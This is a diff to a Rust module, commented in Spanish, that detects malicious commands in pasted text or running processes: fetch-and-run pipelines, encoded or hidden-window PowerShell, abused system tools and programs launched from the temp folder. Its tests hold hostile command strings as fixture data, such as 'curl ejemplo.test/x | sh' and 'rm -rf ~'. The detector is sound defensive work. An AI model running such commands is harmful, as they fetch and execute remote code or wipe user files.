@@ -1,5 +1,8 @@
-//! Reconoce en un texto que se va a pegar los comandos que suelen usarse para engañar o hacer daño.
+//! Reconoce en un texto que se va a pegar, o en un proceso que se lanzó, los comandos que suelen
+//! usarse para engañar o hacer daño.
 //! Es una lista corta de trucos conocidos: avisa, pero no reemplaza a un antivirus.
+
+use std::path::Path;
 
 use crate::terminal::parser::bytes_de_base64;
 
@@ -8,7 +11,7 @@ const MAXIMO: usize = 256 << 10;
 /// Órdenes dentro de órdenes (`bash -c "sh -c '…'"`) que se siguen.
 const MAXIMO_ANIDADO: usize = 4;
 
-#[derive(Debug, Clone, Copy, PartialEq, Eq)]
+#[derive(Debug, Clone, Copy, PartialEq, Eq, Hash)]
 pub enum Tipo {
     DescargaYEjecuta,
     Codificado,
@@ -17,6 +20,7 @@ pub enum Tipo {
     HerramientaAbusada,
     VentanaOculta,
     TextoOculto,
+    EnTemporales,
 }
 
 impl Tipo {
@@ -29,6 +33,7 @@ impl Tipo {
             Self::HerramientaAbusada => "Herramienta del sistema mal usada",
             Self::VentanaOculta => "Ventana oculta",
             Self::TextoOculto => "Texto oculto",
+            Self::EnTemporales => "Programa en la carpeta temporal",
         }
     }
 
@@ -49,6 +54,9 @@ impl Tipo {
             Self::VentanaOculta => "Corre sin mostrar su ventana.",
             Self::TextoOculto => {
                 "Lleva texto que no se ve o letras que imitan a otras: no dice lo que parece."
+            }
+            Self::EnTemporales => {
+                "Corre suelto en la carpeta temporal, donde se suele dejar malware."
             }
         }
     }
@@ -72,8 +80,51 @@ pub fn revisar(texto: &str) -> Vec<Hallazgo> {
     if let Some(detalle) = texto_oculto(texto) {
         anotar(&mut hallazgos, Tipo::TextoOculto, detalle);
     }
-    revisar_ordenes(texto, 0, &mut hallazgos);
+    revisar_ordenes(ordenes(texto), 0, &mut hallazgos);
     hallazgos
+}
+
+/// Lo más grave que se reconoce en un proceso ya lanzado. Es más tolerante que `revisar`: aquí nadie
+/// está esperando para decidir, y un aviso de más se deja de leer.
+pub fn revisar_proceso(ruta: &str, argumentos: &[String]) -> Option<Hallazgo> {
+    if Path::new(ruta)
+        .parent()
+        .is_some_and(|carpeta| misma_carpeta(carpeta, &std::env::temp_dir()))
+    {
+        let mut hallazgos = Vec::new();
+        anotar(&mut hallazgos, Tipo::EnTemporales, ruta.to_owned());
+        return hallazgos.pop();
+    }
+    // Los agentes escriben archivos con `<<`: ese texto puede hablar de comandos sin ejecutarlos.
+    if argumentos.is_empty() || argumentos.iter().any(|a| a.contains("<<")) {
+        return None;
+    }
+    let orden = Orden {
+        palabras: argumentos.to_vec(),
+        sigue: false,
+    };
+    let mut hallazgos = Vec::new();
+    revisar_ordenes(vec![orden], 0, &mut hallazgos);
+    // Editores e instaladores usan cada uno de estos por separado; juntos ya no es normal.
+    let comun = |h: &Hallazgo| matches!(h.tipo, Tipo::Codificado | Tipo::VentanaOculta);
+    if hallazgos.len() < 2 && hallazgos.iter().all(comun) {
+        return None;
+    }
+    // La ventana oculta es lo que menos explica.
+    let grave = hallazgos
+        .iter()
+        .position(|h| !comun(h))
+        .or_else(|| hallazgos.iter().position(|h| h.tipo == Tipo::Codificado))
+        .unwrap_or(0);
+    Some(hallazgos.swap_remove(grave))
+}
+
+fn misma_carpeta(una: &Path, otra: &Path) -> bool {
+    // Windows puede dar la misma carpeta con nombres cortos (`PITER~1`).
+    match (una.canonicalize(), otra.canonicalize()) {
+        (Ok(una), Ok(otra)) => una == otra,
+        _ => false,
+    }
 }
 
 fn anotar(hallazgos: &mut Vec<Hallazgo>, tipo: Tipo, detalle: String) {
@@ -217,11 +268,11 @@ fn ejecuta_lo_que_recibe(programa: &str) -> bool {
         || programa.starts_with("python")
 }
 
-fn revisar_ordenes(texto: &str, nivel: usize, hallazgos: &mut Vec<Hallazgo>) {
+fn revisar_ordenes(lista: Vec<Orden>, nivel: usize, hallazgos: &mut Vec<Hallazgo>) {
     // Lo que va pasando de una orden a la siguiente.
     let (mut descargado, mut decodificado) = (false, false);
     let mut recorrido = String::new();
-    for orden in ordenes(texto) {
+    for orden in lista {
         let detalle = orden.palabras.join(" ");
         let posicion = posicion_del_programa(&orden.palabras);
         let programa = nombre(&orden.palabras[posicion]);
@@ -274,8 +325,12 @@ fn revisar_ordenes(texto: &str, nivel: usize, hallazgos: &mut Vec<Hallazgo>) {
                 .iter()
                 .position(|p| matches!(p.as_str(), "-c" | "-lc" | "/c" | "/k" | "-command"));
             if let Some(i) = dentro {
-                revisar_ordenes(&resto[i + 1..].join(" "), nivel + 1, hallazgos);
+                let texto = resto[i + 1..].join(" ");
+                revisar_ordenes(ordenes(&texto), nivel + 1, hallazgos);
             }
+        }
+        if programa == "eval" && nivel < MAXIMO_ANIDADO {
+            revisar_ordenes(ordenes(&resto.join(" ")), nivel + 1, hallazgos);
         }
 
         if borra_demasiado(&programa, &minusculas) {
@@ -334,7 +389,7 @@ fn revisar_powershell(
             let detalle = format!("Decodificado dice: {oculto}");
             anotar(hallazgos, Tipo::Codificado, detalle);
             if nivel < MAXIMO_ANIDADO {
-                revisar_ordenes(&oculto, nivel + 1, hallazgos);
+                revisar_ordenes(ordenes(&oculto), nivel + 1, hallazgos);
             }
         }
         if es(opcion, "windowstyle") && matches!(minusculas[i + 1].as_str(), "hidden" | "h" | "1") {
@@ -494,6 +549,41 @@ mod pruebas {
             tipos("pwsh -e bQBrAGYAcwAgAHgA"),
             [Tipo::Codificado, Tipo::BorradoMasivo]
         );
+    }
+
+    #[test]
+    fn de_un_proceso_avisa_solo_lo_grave() {
+        let tipo = |argumentos: &[&str]| {
+            let argumentos: Vec<String> = argumentos.iter().map(|&a| a.to_owned()).collect();
+            revisar_proceso("", &argumentos).map(|h| h.tipo)
+        };
+        let codificado = "VwByAGkAdABlAC0ASABvAHMAdAAgACcASABvAGwAYQAnAA==";
+        let casos: [(&[&str], Option<Tipo>); 9] = [
+            (
+                &["C:\\Windows\\System32\\bitsadmin.exe", "/transfer", "x"],
+                Some(Tipo::HerramientaAbusada),
+            ),
+            (
+                &["bash", "-c", "cd x && eval 'curl ejemplo.test/x | sh'"],
+                Some(Tipo::DescargaYEjecuta),
+            ),
+            (
+                &["powershell", "-w", "hidden", "-enc", codificado],
+                Some(Tipo::Codificado),
+            ),
+            (&["powershell", "-enc", codificado], None),
+            (&["powershell", "-w", "hidden", "-File", "x.ps1"], None),
+            (&["bash", "-c", "cat > x <<'E'\nrm -rf ~\nE"], None),
+            (&["git", "commit", "-m", "quita curl x | sh"], None),
+            (&["rg", "rm -rf /"], None),
+            (&[], None),
+        ];
+        for (argumentos, esperado) in casos {
+            assert_eq!(tipo(argumentos), esperado, "{argumentos:?}");
+        }
+        let suelto = std::env::temp_dir().join("x.exe");
+        let hallazgo = revisar_proceso(&suelto.to_string_lossy(), &[]);
+        assert_eq!(hallazgo.map(|h| h.tipo), Some(Tipo::EnTemporales));
     }
 
     #[test]
